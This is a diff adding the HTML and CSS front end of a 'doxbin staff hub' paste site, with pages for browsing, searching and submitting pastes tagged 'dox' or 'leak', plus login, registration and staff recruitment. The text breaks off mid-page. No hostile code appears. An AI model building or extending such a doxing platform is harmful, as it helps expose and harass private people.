@@ -1,0 +1,1203 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8"/>
+<meta name="viewport" content="width=device-width,initial-scale=1.0"/>
+<title id="page-title">doxbin · staff hub</title>
+<link href="https://fonts.googleapis.com/css2?family=Share+Tech+Mono&family=VT323&display=swap" rel="stylesheet"/>
+<style>
+:root{
+  --bg:#080808;--bg2:#0d0d0d;--bg3:#111;--bg4:#151515;
+  --b1:#1a1a1a;--b2:#222;--b3:#2c2c2c;
+  --text:#bdbdbd;--dim:#4a4a4a;--dimmer:#282828;
+  --acc:#cc0000;--acc2:#ff2222;
+  --grn:#1b5e20;--grn2:#3d9140;
+  --ylw:#7a5400;--ylw2:#c9960a;
+  --mono:'Share Tech Mono','Courier New',monospace;
+}
+*,*::before,*::after{box-sizing:border-box;margin:0;padding:0}
+html,body{background:var(--bg);color:var(--text);font-family:var(--mono);font-size:13px;line-height:1.6;min-height:100vh}
+
+a{color:var(--dim);text-decoration:none}
+a:hover{color:var(--text);text-decoration:underline}
+::-webkit-scrollbar{width:6px;height:6px}
+::-webkit-scrollbar-track{background:var(--bg2)}
+::-webkit-scrollbar-thumb{background:#222}
+::-webkit-scrollbar-thumb:hover{background:#333}
+
+/* ── TOPBAR ── */
+#topbar{background:#050505;border-bottom:1px solid #0f0f0f;padding:4px 0;font-size:11px;color:#282828}
+#tbi{max-width:1020px;margin:0 auto;padding:0 14px;display:flex;justify-content:space-between;align-items:center}
+#tbi .r a{margin-left:10px;font-size:10px;color:#2a2a2a}
+#tbi .r a:hover{color:#555}
+#logged-as{color:#333}
+#logged-as .uname{color:#4a4a4a}
+
+/* ── HEADER ── */
+header{background:var(--bg2);border-bottom:1px solid var(--b1)}
+#hdr{max-width:1020px;margin:0 auto;padding:8px 14px;display:flex;align-items:center;gap:12px}
+#logo-txt{font-family:'VT323',monospace;font-size:36px;color:#d0d0d0;letter-spacing:4px;line-height:1;cursor:pointer}
+#logo-txt:hover{color:#e0e0e0}
+#logo-txt span{color:var(--acc2)}
+#tagline{font-size:10px;color:#1e1e1e;letter-spacing:1px;text-transform:uppercase;margin-top:1px}
+#hdr-r{margin-left:auto;text-align:right;font-size:11px;color:#1e1e1e;line-height:2}
+.pulse{display:inline-block;width:6px;height:6px;background:var(--grn2);border-radius:50%;box-shadow:0 0 4px var(--grn2);animation:bpulse 2.4s ease-in-out infinite;vertical-align:middle;margin-right:4px}
+@keyframes bpulse{0%,100%{opacity:1}50%{opacity:.25}}
+
+/* ── NAV ── */
+nav{background:var(--bg3);border-bottom:1px solid var(--b1);position:sticky;top:0;z-index:100}
+#nav-inner{max-width:1020px;margin:0 auto;padding:0 14px;display:flex}
+nav a.nav-link{display:inline-block;padding:6px 13px;font-size:12px;color:#333;border-right:1px solid var(--b1);transition:all .15s;cursor:pointer}
+nav a.nav-link:first-child{border-left:1px solid var(--b1)}
+nav a.nav-link:hover{background:#161616;color:#777;text-decoration:none}
+nav a.nav-link.act{color:#777;background:#131313}
+#nav-auth{margin-left:auto;display:flex}
+nav a.nav-link.auth-btn{border-left:1px solid var(--b1);color:#2a2a2a}
+nav a.nav-link.auth-btn:hover{color:#555}
+nav a.nav-link.logout-btn{color:#3a1010}
+nav a.nav-link.logout-btn:hover{color:#7a2020}
+
+/* ── LAYOUT ── */
+#wrap{max-width:1020px;margin:18px auto;padding:0 14px;display:grid;grid-template-columns:1fr 192px;gap:14px}
+#wrap.full-width{grid-template-columns:1fr}
+main{min-width:0}
+
+/* ── SIDEBAR ── */
+aside{display:flex;flex-direction:column;gap:11px}
+.sb{background:var(--bg2);border:1px solid var(--b1)}
+.sb-t{background:var(--bg3);border-bottom:1px solid var(--b1);padding:4px 9px;font-size:10px;color:#303030;text-transform:uppercase;letter-spacing:1.2px}
+.sb ul{list-style:none;padding:4px 0}
+.sb ul li a.nav-link,.sb ul li span.nav-link{display:block;padding:3px 9px;font-size:11px;color:#2e2e2e;cursor:pointer}
+.sb ul li a.nav-link:hover,.sb ul li span.nav-link:hover{background:#131313;color:#555;text-decoration:none}
+.sb ul li a.nav-link.act,.sb ul li span.nav-link.act{color:#555}
+.sb-p{padding:7px 9px}
+.sr{display:flex;justify-content:space-between;padding:2px 0;border-bottom:1px solid #0f0f0f;font-size:11px;color:#2e2e2e}
+.sr:last-child{border-bottom:none}
+.sv{color:#4a4a4a}.sv.ok{color:var(--grn2)}.sv.bad{color:var(--acc)}.sv.warn{color:var(--ylw2)}
+.staff-row{display:flex;align-items:center;padding:3px 9px;font-size:11px;color:#333;border-bottom:1px solid #0f0f0f}
+.staff-row:last-child{border-bottom:none}
+.sr-role{margin-left:auto;font-size:9px;text-transform:uppercase}
+.sr-adm{color:#5c1a1a}.sr-mod{color:#1a3d1a}.sr-dev{color:#1a2e4a}
+
+/* ── BREADCRUMB ── */
+.bc{font-size:11px;color:#222;margin-bottom:11px}
+.bc a,.bc span.nav-link{color:#222;cursor:pointer}
+.bc a:hover,.bc span.nav-link:hover{color:#444}
+
+/* ── PAGE TRANSITIONS ── */
+.page{display:none;animation:fadein .18s ease}
+.page.active{display:block}
+@keyframes fadein{from{opacity:0;transform:translateY(4px)}to{opacity:1;transform:translateY(0)}}
+
+/* ── PASTE LIST ── */
+.paste-table{width:100%;border-collapse:collapse}
+.paste-table thead tr{background:var(--bg3);border-bottom:1px solid var(--b2)}
+.paste-table thead th{padding:5px 9px;font-size:10px;color:#2e2e2e;text-transform:uppercase;letter-spacing:.8px;text-align:left;font-weight:normal}
+.paste-table tbody tr{border-bottom:1px solid #0e0e0e;transition:background .1s}
+.paste-table tbody tr:hover{background:var(--bg3)}
+.paste-table tbody td{padding:5px 9px;font-size:12px;vertical-align:middle}
+.pt-title{color:#555;cursor:pointer;max-width:300px;overflow:hidden;text-overflow:ellipsis;white-space:nowrap}
+.pt-title:hover{color:#888;text-decoration:underline}
+.pt-user{color:#333;cursor:pointer;font-size:11px}
+.pt-user:hover{color:#555}
+.pt-date{color:#222;font-size:10px;white-space:nowrap}
+.pt-views{color:#333;font-size:11px;text-align:right}
+.pt-cat{font-size:10px;padding:1px 6px;border:1px solid;display:inline-block}
+.cat-dox{color:#5c1a1a;border-color:#2a0a0a;background:#0d0404}
+.cat-info{color:#1a3a5c;border-color:#0a1a2a;background:#040a10}
+.cat-leak{color:#4a3a10;border-color:#2a200a;background:#0d0c04}
+.cat-other{color:#2a2a2a;border-color:#1a1a1a;background:#0a0a0a}
+
+/* ── PAGINATION ── */
+.pagination{display:flex;align-items:center;gap:5px;margin-top:11px;font-size:11px}
+.pg-btn{padding:3px 9px;background:var(--bg3);border:1px solid var(--b2);color:#333;cursor:pointer;transition:all .15s}
+.pg-btn:hover{background:var(--b1);color:#666}
+.pg-btn.act{background:var(--b1);color:#666;cursor:default}
+.pg-btn:disabled{opacity:.3;cursor:not-allowed}
+
+/* ── BOXES ── */
+.box{background:var(--bg2);border:1px solid var(--b1);margin-bottom:12px}
+.box-h{background:var(--bg3);border-bottom:1px solid var(--b1);padding:5px 11px;font-size:10px;color:#333;text-transform:uppercase;letter-spacing:1.2px;display:flex;justify-content:space-between;align-items:center}
+.box-b{padding:11px 13px}
+.box-b p{font-size:12px;color:#3a3a3a;line-height:1.8;margin-bottom:7px}
+
+/* ── STATS BANNER ── */
+.stats-row{display:flex;gap:14px;margin-bottom:13px;flex-wrap:wrap}
+.stat-card{flex:1;min-width:90px;background:var(--bg2);border:1px solid var(--b1);padding:8px 11px}
+.stat-card .sc-val{font-family:'VT323',monospace;font-size:28px;color:#555;line-height:1}
+.stat-card .sc-lbl{font-size:10px;color:#222;text-transform:uppercase;letter-spacing:.8px;margin-top:2px}
+.stat-card.ok .sc-val{color:var(--grn2)}
+.stat-card.bad .sc-val{color:var(--acc)}
+
+/* ── SEARCH ── */
+.search-bar{display:flex;gap:8px;margin-bottom:12px}
+.search-bar input{flex:1;background:var(--bg3);border:1px solid var(--b2);color:var(--text);font-family:var(--mono);font-size:12px;padding:6px 9px;outline:none;transition:border-color .2s}
+.search-bar input:focus{border-color:#333}
+.search-bar select{background:var(--bg3);border:1px solid var(--b2);color:#4a4a4a;font-family:var(--mono);font-size:12px;padding:6px 9px;outline:none;cursor:pointer}
+.search-bar button{padding:6px 16px;background:var(--bg3);border:1px solid var(--b2);color:#3a3a3a;font-family:var(--mono);font-size:12px;cursor:pointer;transition:all .15s;letter-spacing:1px}
+.search-bar button:hover{background:var(--b1);color:#666}
+#search-results-info{font-size:11px;color:#2a2a2a;margin-bottom:8px}
+
+/* ── AUTH FORMS ── */
+.auth-wrap{max-width:380px;margin:0 auto}
+.auth-box{background:var(--bg2);border:1px solid var(--b1)}
+.auth-h{background:var(--bg3);border-bottom:1px solid var(--b1);padding:8px 14px;font-family:'VT323',monospace;font-size:22px;color:#888;letter-spacing:2px;display:flex;align-items:center;gap:10px}
+.auth-h span{font-size:24px}
+.auth-b{padding:18px 16px}
+.auth-err{background:#0d0000;border:1px solid #2a0000;border-left:2px solid var(--acc);padding:7px 10px;font-size:11px;color:#7a3333;margin-bottom:12px;display:none}
+.auth-err.show{display:block}
+.auth-ok{background:#040d04;border:1px solid var(--grn);border-left:2px solid var(--grn2);padding:7px 10px;font-size:11px;color:#3d7a3d;margin-bottom:12px;display:none}
+.auth-ok.show{display:block}
+.fr{margin-bottom:10px}
+.fr label{display:block;font-size:10px;color:#2e2e2e;margin-bottom:3px;text-transform:uppercase;letter-spacing:.6px}
+.fr label .hint{text-transform:none;letter-spacing:0;color:#1e1e1e;font-size:10px;margin-left:5px}
+input[type=text],input[type=password],input[type=email],input[type=number],select,textarea{
+  width:100%;background:var(--bg3);border:1px solid var(--b2);color:var(--text);
+  font-family:var(--mono);font-size:12px;padding:6px 8px;outline:none;
+  transition:border-color .2s;appearance:none;-webkit-appearance:none}
+input:focus,select:focus,textarea:focus{border-color:#333}
+input.err-f{border-color:#440000!important}
+input.ok-f{border-color:#1a3d1a}
+.err-msg{font-size:10px;color:var(--acc2);margin-top:3px;display:none}
+.err-msg.show{display:block}
+.auth-footer{font-size:11px;color:#2a2a2a;text-align:center;margin-top:12px;padding-top:10px;border-top:1px solid var(--b1)}
+.auth-footer span.nav-link{color:#333;cursor:pointer}
+.auth-footer span.nav-link:hover{color:#555}
+
+/* ── BUTTONS ── */
+.btn{display:inline-block;padding:6px 20px;font-family:var(--mono);font-size:12px;border:1px solid;cursor:pointer;letter-spacing:1.5px;text-transform:uppercase;transition:all .15s}
+.btn-primary{background:#120e00;border-color:var(--ylw);color:var(--ylw2)}
+.btn-primary:hover{background:#1c1500;color:#e0aa20}
+.btn-secondary{background:transparent;border-color:var(--b2);color:#2a2a2a}
+.btn-secondary:hover{color:#444;border-color:#333}
+.btn-danger{background:#0d0000;border-color:#550000;color:#aa3333}
+.btn-danger:hover{background:#120000;color:#cc4444}
+.btn-full{width:100%;text-align:center;display:block}
+
+/* ── PASTE VIEW ── */
+.paste-view-meta{display:flex;flex-wrap:wrap;gap:8px;margin-bottom:11px}
+.pvm{background:var(--bg3);border:1px solid var(--b1);padding:5px 10px;font-size:11px;color:#2e2e2e}
+.pvm .pvm-val{color:#4a4a4a;margin-left:5px}
+.paste-content{background:#050505;border:1px solid var(--b1);padding:14px;font-family:var(--mono);font-size:12px;color:#5a5a5a;line-height:1.8;white-space:pre-wrap;word-break:break-all;max-height:500px;overflow-y:auto;margin-bottom:11px}
+
+/* ── SUBMIT PASTE ── */
+.tag-row{display:flex;gap:8px;flex-wrap:wrap;margin-bottom:9px}
+.tag{font-size:10px;padding:2px 8px;border:1px solid;cursor:pointer;transition:all .15s;text-transform:uppercase;letter-spacing:.8px}
+.tag:hover{opacity:.8}
+.tag.sel{opacity:1!important}
+.tag-dox{color:#7a2222;border-color:#330a0a;background:#080202}.tag-dox.sel{background:#1a0404;color:#cc4444}
+.tag-leak{color:#5a4a10;border-color:#2a2000;background:#080600}.tag-leak.sel{background:#1a1400;color:#c9960a}
+.tag-info{color:#1a3a5c;border-color:#0a1a2a;background:#020408}.tag-info.sel{background:#041020;color:#4488cc}
+.tag-other{color:#2a2a2a;border-color:#1a1a1a;background:#050505}.tag-other.sel{background:#111;color:#555}
+
+/* ── NOTICE ── */
+.notice-bar{display:flex;align-items:center;gap:9px;padding:7px 11px;margin-bottom:11px;font-size:12px}
+.notice-ok{background:#030903;border:1px solid var(--grn);border-left:3px solid var(--grn2);color:#2d5c2d}
+.notice-warn{background:#0a0800;border:1px solid var(--ylw);border-left:3px solid var(--ylw2);color:#5a4410}
+.notice-err{background:#0a0000;border:1px solid #440000;border-left:3px solid var(--acc);color:#6a2222}
+
+/* ── RECRUITMENT (STAFF) ── */
+.req-g{display:grid;grid-template-columns:repeat(3,1fr);gap:8px;margin-bottom:9px}
+.req{background:var(--bg3);border:1px solid var(--b1);padding:7px 9px}
+.req-l{font-size:9px;color:#222;text-transform:uppercase;letter-spacing:.8px;margin-bottom:3px}
+.req-v{font-size:11px;color:#444}.req-v.ok{color:var(--grn2)}.req-v.warn{color:var(--ylw2)}.req-v.bad{color:var(--acc2)}
+.role-cards{display:flex;flex-direction:column;gap:7px}
+.rc{background:var(--bg3);border:1px solid var(--b1);padding:9px 11px;display:flex;gap:10px;transition:border-color .2s;cursor:pointer}
+.rc:hover:not(.rc-dis){border-color:var(--b2)}
+.rc input[type=radio]{margin-top:3px;accent-color:var(--ylw2);cursor:pointer;flex-shrink:0}
+.rc label{cursor:pointer;flex:1}
+.rc-dis{opacity:.35;pointer-events:none}
+.rc-name{font-size:13px;color:#666;margin-bottom:2px}
+.rc-desc{font-size:11px;color:#2e2e2e;line-height:1.7}
+.rc-slots{font-size:10px;color:#222;margin-top:2px}
+.tag-open{background:#050d05;color:var(--grn2);border:1px solid var(--grn);font-size:9px;padding:1px 6px;text-transform:uppercase;letter-spacing:.8px;display:inline-block;vertical-align:middle;margin-left:7px}
+.tag-lim{background:#0a0800;color:var(--ylw2);border:1px solid var(--ylw);font-size:9px;padding:1px 6px;text-transform:uppercase;letter-spacing:.8px;display:inline-block;vertical-align:middle;margin-left:7px}
+.tag-cls{background:#0a0000;color:#4a2020;border:1px solid #220000;font-size:9px;padding:1px 6px;text-transform:uppercase;letter-spacing:.8px;display:inline-block;vertical-align:middle;margin-left:7px}
+.fg2{display:grid;grid-template-columns:1fr 1fr;gap:9px}
+.fg3{display:grid;grid-template-columns:1fr 1fr 1fr;gap:9px}
+.fs-title{font-size:10px;color:#2a2a2a;text-transform:uppercase;letter-spacing:1.4px;margin-bottom:8px;padding-bottom:5px;border-bottom:1px dashed #111}
+.divider{border:none;border-top:1px dashed #111;margin:15px 0}
+.ck-row{display:flex;align-items:flex-start;gap:7px;margin-bottom:6px;font-size:11px;color:#2e2e2e;line-height:1.6}
+.ck-row input[type=checkbox]{width:auto;margin-top:2px;accent-color:var(--ylw2);cursor:pointer;flex-shrink:0}
+.hint-r{float:right}
+.submit-area{background:var(--bg3);border:1px solid var(--b1);padding:11px 13px;margin-top:4px}
+.submit-area p{font-size:11px;color:#222;margin-bottom:9px;line-height:1.7}
+
+/* ── BAN LIST ── */
+.ban-row{display:flex;align-items:center;gap:10px;padding:5px 9px;border-bottom:1px solid #0e0e0e;font-size:11px;transition:background .1s}
+.ban-row:hover{background:var(--bg3)}
+.ban-user{color:#333;min-width:120px}
+.ban-reason{color:#222;flex:1;font-size:10px}
+.ban-by{color:#1e1e1e;font-size:10px;min-width:80px;text-align:right}
+.ban-date{color:#181818;font-size:10px;min-width:100px;text-align:right}
+.ban-badge{font-size:9px;padding:1px 6px;text-transform:uppercase;letter-spacing:.8px;margin-left:6px}
+.ban-perm{color:#7a2222;background:#0d0202;border:1px solid #2a0000}
+.ban-temp{color:#4a3a10;background:#0a0800;border:1px solid #1e1600}
+
+/* ── MODAL ── */
+#modal{display:none;position:fixed;inset:0;background:rgba(0,0,0,.9);z-index:10000;align-items:center;justify-content:center}
+#modal.show{display:flex}
+.modal-box{background:var(--bg2);border:1px solid var(--b2);border-top:2px solid var(--ylw2);padding:26px 30px;max-width:440px;width:90%;animation:mi .22s ease}
+@keyframes mi{from{transform:translateY(-16px);opacity:0}to{transform:translateY(0);opacity:1}}
+.m-icon{font-family:'VT323',monospace;font-size:54px;color:var(--ylw2);display:block;text-align:center;margin-bottom:6px}
+.m-title{font-family:'VT323',monospace;font-size:24px;color:#bbb;letter-spacing:2px;text-align:center;margin-bottom:10px}
+.m-body{font-size:12px;color:#3a3a3a;line-height:1.9;text-align:center;margin-bottom:14px}
+.m-ref{font-size:10px;color:#1e1e1e;text-align:center;margin-bottom:16px}
+.m-close{display:block;margin:0 auto;padding:6px 22px;background:#120e00;border:1px solid var(--ylw);color:var(--ylw2);font-family:var(--mono);font-size:12px;letter-spacing:2px;text-transform:uppercase;cursor:pointer}
+
+/* ── FOOTER ── */
+footer{border-top:1px solid var(--b1);background:var(--bg2);margin-top:24px;padding:10px 0}
+#ftr{max-width:1020px;margin:0 auto;padding:0 14px;display:flex;justify-content:space-between;font-size:10px;color:#1a1a1a}
+#ftr a{color:#1a1a1a}
+#ftr a:hover{color:#333}
+.fl{display:flex;gap:12px}
+.stamp{text-align:center;font-size:10px;color:#0e0e0e;padding:4px;letter-spacing:2px}
+
+@media(max-width:720px){
+  #wrap{grid-template-columns:1fr}
+  aside{display:none}
+  .req-g,.fg2,.fg3{grid-template-columns:1fr}
+}
+</style>
+</head>
+<body>
+
+<!-- TOPBAR -->
+<div id="topbar">
+  <div id="tbi">
+    <div id="logged-as">▸ not logged in &nbsp;·&nbsp; <span class="nav-link" onclick="nav('login')" style="color:#2e2e2e;cursor:pointer">login</span> &nbsp;/&nbsp; <span class="nav-link" onclick="nav('register')" style="color:#2e2e2e;cursor:pointer">register</span></div>
+    <div class="r">
+      <a class="nav-link" onclick="nav('rules')">rules</a>
+      <a href="#">faq</a>
+      <a href="#">irc</a>
+      <a href="#">telegram</a>
+      <a href="#">tor</a>
+    </div>
+  </div>
+</div>
+
+<!-- HEADER -->
+<header>
+  <div id="hdr">
+    <div onclick="nav('home')" style="cursor:pointer">
+      <div id="logo-txt">dox<span>bin</span> <span style="font-size:18px;color:#2a2a2a;letter-spacing:2px">staff hub</span></div>
+      <div id="tagline">staff hub · est. 2011</div>
+    </div>
+    <div id="hdr-r">
+      <span class="pulse"></span><span id="online-disp" style="color:#2a2a2a">—</span><br>
+      <span style="color:#111;font-size:10px">build stable · v4.2.1</span>
+    </div>
+  </div>
+</header>
+
+<!-- NAV -->
+<nav>
+  <div id="nav-inner">
+    <a class="nav-link" id="nav-home" onclick="nav('home')">home</a>
+    <a class="nav-link" id="nav-recent" onclick="nav('recent')">recent</a>
+    <a class="nav-link" id="nav-search" onclick="nav('search')">search</a>
+    <a class="nav-link" id="nav-submit" onclick="nav('submit')">submit paste</a>
+    <a class="nav-link" id="nav-staff" onclick="nav('staff')">staff</a>
+    <a class="nav-link" id="nav-bans" onclick="nav('bans')">ban list</a>
+    <div id="nav-auth" style="margin-left:auto;display:flex">
+      <a class="nav-link auth-btn" href="#">irc</a>
+      <a class="nav-link auth-btn" id="nav-login" onclick="nav('login')">login</a>
+      <a class="nav-link auth-btn" id="nav-register" onclick="nav('register')">register</a>
+    </div>
+  </div>
+</nav>
+
+<!-- ════════════════ PAGES ════════════════ -->
+<div id="wrap">
+<main>
+
+<!-- ── HOME ── -->
+<div class="page active" id="page-home">
+  <div class="bc"><span class="nav-link" onclick="nav('home')">home</span></div>
+
+  <div class="stats-row" id="home-stats">
+    <div class="stat-card"><div class="sc-val" id="s-pastes">1,847,293</div><div class="sc-lbl">total pastes</div></div>
+    <div class="stat-card ok"><div class="sc-val" id="s-online">—</div><div class="sc-lbl">online now</div></div>
+    <div class="stat-card"><div class="sc-val">94,711</div><div class="sc-lbl">registered users</div></div>
+    <div class="stat-card bad"><div class="sc-val">12,408</div><div class="sc-lbl">banned users</div></div>
+  </div>
+
+  <div class="notice-bar notice-ok">
+    <span class="pulse"></span>
+    <div>Staff applications are <strong style="color:#4a9a4a">OPEN</strong> — deadline 2026-06-01 &nbsp;·&nbsp; <span class="nav-link" onclick="nav('staff')" style="cursor:pointer;color:#2d5c2d;text-decoration:underline">apply now</span></div>
+  </div>
+
+  <div class="box">
+    <div class="box-h"><span>recent pastes</span><span class="nav-link" onclick="nav('recent')" style="cursor:pointer;color:#222;font-size:10px">view all »</span></div>
+    <div class="box-b" style="padding:0">
+      <table class="paste-table" id="home-paste-table"></table>
+    </div>
+  </div>
+
+  <div class="box">
+    <div class="box-h"><span>most viewed · 24h</span></div>
+    <div class="box-b" style="padding:0">
+      <table class="paste-table" id="home-top-table"></table>
+    </div>
+  </div>
+</div>
+
+<!-- ── RECENT ── -->
+<div class="page" id="page-recent">
+  <div class="bc"><span class="nav-link" onclick="nav('home')">home</span> › <span>recent pastes</span></div>
+  <div class="box">
+    <div class="box-h">
+      <span>recent pastes</span>
+      <span style="color:#1e1e1e;font-size:10px" id="recent-showing">showing 1–20</span>
+    </div>
+    <div class="box-b" style="padding:0">
+      <table class="paste-table" id="recent-table"></table>
+    </div>
+    <div style="padding:8px 10px">
+      <div class="pagination" id="recent-pager"></div>
+    </div>
+  </div>
+</div>
+
+<!-- ── SEARCH ── -->
+<div class="page" id="page-search">
+  <div class="bc"><span class="nav-link" onclick="nav('home')">home</span> › <span>search</span></div>
+  <div class="box">
+    <div class="box-h"><span>search pastes</span></div>
+    <div class="box-b">
+      <div class="search-bar">
+        <input type="text" id="search-input" placeholder="search titles, content, usernames..." onkeydown="if(event.key==='Enter')doSearch()"/>
+        <select id="search-cat">
+          <option value="">all categories</option>
+          <option value="dox">dox</option>
+          <option value="leak">leak</option>
+          <option value="info">info</option>
+          <option value="other">other</option>
+        </select>
+        <select id="search-sort">
+          <option value="new">newest first</option>
+          <option value="old">oldest first</option>
+          <option value="views">most viewed</option>
+        </select>
+        <button onclick="doSearch()">search</button>
+      </div>
+      <div id="search-results-info"></div>
+      <table class="paste-table" id="search-table"></table>
+      <div class="pagination" id="search-pager" style="margin-top:11px"></div>
+    </div>
+  </div>
+</div>
+
+<!-- ── PASTE VIEW ── -->
+<div class="page" id="page-paste">
+  <div class="bc"><span class="nav-link" onclick="nav('home')">home</span> › <span class="nav-link" onclick="nav('recent')">recent</span> › <span id="pv-bc">paste</span></div>
+  <div class="box">
+    <div class="box-h"><span id="pv-title">—</span><span id="pv-cat-badge"></span></div>
+    <div class="box-b">
+      <div class="paste-view-meta" id="pv-meta"></div>
+      <div class="paste-content" id="pv-content"></div>
+      <div style="display:flex;gap:8px;margin-top:4px">
+        <button class="btn btn-secondary" onclick="nav('recent')">« back</button>
+        <button class="btn btn-danger" onclick="showModal('report')">report paste</button>
+      </div>
+    </div>
+  </div>
+</div>
+
+<!-- ── SUBMIT ── -->
+<div class="page" id="page-submit">
+  <div class="bc"><span class="nav-link" onclick="nav('home')">home</span> › <span>submit paste</span></div>
+  <div class="box">
+    <div class="box-h"><span>submit a paste</span></div>
+    <div class="box-b">
+      <div id="submit-login-notice" class="notice-bar notice-warn" style="display:none">
+        <div>You must be <strong>logged in</strong> to submit pastes. <span class="nav-link" onclick="nav('login')" style="cursor:pointer;text-decoration:underline">Login here</span> or <span class="nav-link" onclick="nav('register')" style="cursor:pointer;text-decoration:underline">register</span>.</div>
+      </div>
+      <div id="submit-form-inner">
+        <div class="fr">
+          <label>title <span style="color:var(--acc)">*</span></label>
+          <input type="text" id="sub-title" placeholder="paste title (keep it descriptive)"/>
+          <div class="err-msg" id="e-sub-title">▸ title is required</div>
+        </div>
+        <div class="fr">
+          <label>category <span style="color:var(--acc)">*</span></label>
+          <div class="tag-row">
+            <span class="tag tag-dox" onclick="selTag('dox',this)">dox</span>
+            <span class="tag tag-leak" onclick="selTag('leak',this)">leak</span>
+            <span class="tag tag-info" onclick="selTag('info',this)">info</span>
+            <span class="tag tag-other sel" onclick="selTag('other',this)">other</span>
+          </div>
+          <input type="hidden" id="sub-cat" value="other"/>
+        </div>
+        <div class="fr">
+          <label>content <span style="color:var(--acc)">*</span> <span class="hint">plain text only — no html</span></label>
+          <textarea id="sub-content" style="min-height:220px;font-size:11px;" placeholder="paste content here..."></textarea>
+          <div class="err-msg" id="e-sub-content">▸ content is required</div>
+        </div>
+        <div class="fr">
+          <label>expiry</label>
+          <select id="sub-exp">
+            <option value="never">never</option>
+            <option value="1h">1 hour</option>
+            <option value="24h">24 hours</option>
+            <option value="7d">7 days</option>
+            <option value="30d">30 days</option>
+          </select>
+        </div>
+        <div style="margin-top:12px">
+          <button class="btn btn-primary" onclick="submitPaste()">submit paste</button>
+          <button class="btn btn-secondary" style="margin-left:8px" onclick="document.getElementById('sub-title').value='';document.getElementById('sub-content').value=''">clear</button>
+        </div>
+      </div>
+    </div>
+  </div>
+</div>
+
+<!-- ── LOGIN ── -->
+<div class="page" id="page-login">
+  <div class="bc"><span class="nav-link" onclick="nav('home')">home</span> › <span>login</span></div>
+  <div class="auth-wrap">
+    <div class="auth-box">
+      <div class="auth-h"><span>▸</span> member login</div>
+      <div class="auth-b">
+        <div class="auth-err" id="login-err"></div>
+        <div class="auth-ok" id="login-ok"></div>
+        <div class="fr">
+          <label>username <span style="color:var(--acc)">*</span></label>
+          <input type="text" id="login-user" placeholder="your username" autocomplete="username" onkeydown="if(event.key==='Enter')doLogin()"/>
+        </div>
+        <div class="fr">
+          <label>password <span style="color:var(--acc)">*</span></label>
+          <input type="password" id="login-pass" placeholder="••••••••" autocomplete="current-password" onkeydown="if(event.key==='Enter')doLogin()"/>
+        </div>
+        <div style="display:flex;align-items:center;justify-content:space-between;margin-top:4px">
+          <label style="font-size:11px;color:#2a2a2a;display:flex;align-items:center;gap:6px;cursor:pointer">
+            <input type="checkbox" id="login-remember" style="width:auto;accent-color:var(--ylw2)"/> remember me
+          </label>
+          <a href="#" style="font-size:11px;color:#222">forgot password?</a>
+        </div>
+        <button class="btn btn-primary btn-full" style="margin-top:14px" onclick="doLogin()">login</button>
+        <div class="auth-footer">don't have an account? <span class="nav-link" onclick="nav('register')">register here</span></div>
+      </div>
+    </div>
+  </div>
+</div>
+
+<!-- ── REGISTER ── -->
+<div class="page" id="page-register">
+  <div class="bc"><span class="nav-link" onclick="nav('home')">home</span> › <span>register</span></div>
+  <div class="auth-wrap">
+    <div class="auth-box">
+      <div class="auth-h"><span>+</span> create account</div>
+      <div class="auth-b">
+        <div class="auth-err" id="reg-err"></div>
+        <div class="auth-ok" id="reg-ok"></div>
+        <div class="notice-bar notice-warn" style="margin-bottom:12px;font-size:11px;padding:6px 10px">
+          <div>Read the <strong>site rules</strong> before registering. Violations result in permanent bans.</div>
+        </div>
+        <div class="fr">
+          <label>username <span style="color:var(--acc)">*</span> <span class="hint">3–20 chars, a-z 0-9 _ only</span></label>
+          <input type="text" id="reg-user" placeholder="choose a username" maxlength="20" autocomplete="username" oninput="valRegField(this,'user')"/>
+          <div class="err-msg" id="e-reg-user">▸ 3–20 chars, letters/numbers/underscores only</div>
+        </div>
+        <div class="fr">
+          <label>email <span style="color:var(--acc)">*</span></label>
+          <input type="text" id="reg-email" placeholder="your@email.com" autocomplete="email" oninput="valRegField(this,'email')"/>
+          <div class="err-msg" id="e-reg-email">▸ valid email required</div>
+        </div>
+        <div class="fr">
+          <label>password <span style="color:var(--acc)">*</span> <span class="hint">minimum 8 chars</span></label>
+          <input type="password" id="reg-pass" placeholder="••••••••" autocomplete="new-password" oninput="valRegField(this,'pass')"/>
+          <div class="err-msg" id="e-reg-pass">▸ minimum 8 characters</div>
+        </div>
+        <div class="fr">
+          <label>confirm password <span style="color:var(--acc)">*</span></label>
+          <input type="password" id="reg-pass2" placeholder="••••••••" autocomplete="new-password" oninput="valRegField(this,'pass2')"/>
+          <div class="err-msg" id="e-reg-pass2">▸ passwords do not match</div>
+        </div>
+        <div class="ck-row" style="margin-top:10px">
+          <input type="checkbox" id="reg-rules" style="width:auto;accent-color:var(--ylw2)"/>
+          <label for="reg-rules" style="cursor:pointer;color:#2a2a2a">I have read and agree to the <span class="nav-link" onclick="nav('rules')" style="text-decoration:underline;color:#333">site rules</span></label>
+        </div>
+        <button class="btn btn-primary btn-full" style="margin-top:14px" onclick="doRegister()">create account</button>
+        <div class="auth-footer">already have an account? <span class="nav-link" onclick="nav('login')">login here</span></div>
+      </div>
+    </div>
+  </div>
+</div>
+
+<!-- ── STAFF ── -->
+<div class="page" id="page-staff">
+  <div class="bc"><span class="nav-link" onclick="nav('home')">home</span> › <span>staff recruitment</span></div>
+
+  <div class="notice-bar notice-ok" style="margin-bottom:12px">
+    <span class="pulse"></span>
+    <div>Applications <strong style="color:#4a9a4a">OPEN</strong> · Cycle 2026-Q1 · Deadline <strong style="color:#5a7a5a">2026-06-01 23:59 UTC</strong> · 14 slots available</div>
+  </div>
+
+  <div class="box">
+    <div class="box-h"><span>about this recruitment</span><span style="color:#1e1e1e;font-size:10px">posted by kt · 2026-03-09</span></div>
+    <div class="box-b">
+      <p>We are accepting applications for trusted community members. All roles are voluntary and unpaid. Accepted staff gain access to the moderation panel, staff IRC, and internal tooling.</p>
+      <p>Applications reviewed in private by the admin team. You will be contacted via onsite PM or IRC within <strong style="color:#555">7–14 days</strong> of the deadline if selected. Do NOT message staff about your application — this results in automatic disqualification.</p>
+      <p style="color:#222;font-size:11px">▸ Submissions are logged with timestamp and IP hash. Submitting false information = permanent ban. One submission per user.</p>
+    </div>
+  </div>
+
+  <div class="box">
+    <div class="box-h"><span>minimum requirements</span></div>
+    <div class="box-b">
+      <div class="req-g">
+        <div class="req"><div class="req-l">account age</div><div class="req-v ok">≥ 6 months</div></div>
+        <div class="req"><div class="req-l">reputation</div><div class="req-v ok">≥ 50 rep</div></div>
